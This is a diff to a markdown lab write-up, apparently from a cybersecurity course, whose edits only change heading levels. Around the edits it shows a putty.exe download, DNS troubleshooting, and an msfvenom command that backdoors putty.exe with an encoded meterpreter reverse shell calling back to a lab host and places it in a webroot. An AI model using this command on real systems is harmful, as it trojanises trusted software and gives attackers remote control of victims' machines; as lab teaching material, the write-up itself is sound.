@@ -280,7 +280,7 @@ wget http://the.earth.li/~sgtatham/putty/latest/x86/putty.exe
 ```
 * Output Screenshot: <img width="842" height="272" alt="image" src="https://github.com/user-attachments/assets/9f568777-7c6f-4b9c-80cd-dc89a2791ea1" />
 
-#### ERROR: Had a "Temporary failure in name resolution."
+### ERROR: Had a "Temporary failure in name resolution."
 * That error is a DNS / networking problem.
 * Troubleshooting commands:
 ```
@@ -323,7 +323,7 @@ echo -e "search cyber.local\nnameserver 10.0.17.2\nnameserver 8.8.8.8" | sudo te
 
 ***
 
-#### Back on track:
+### Back on track:
 * Next, we use `msfvenom` to inject a `meterpreter` reverse payload into our executable, encode it 3 times using `shikata_ga_nai` and save the backdoored file into our webroot directory:
 ```
 sudo msfvenom -a x86 --platform windows -x putty.exe -k -p windows/meterpreter/reverse_tcp lhost=10.0.17.25 lport=5555 -e x86/shikata_ga_nai -i 3 -b "\x00" -f exe -o puttyX.exe
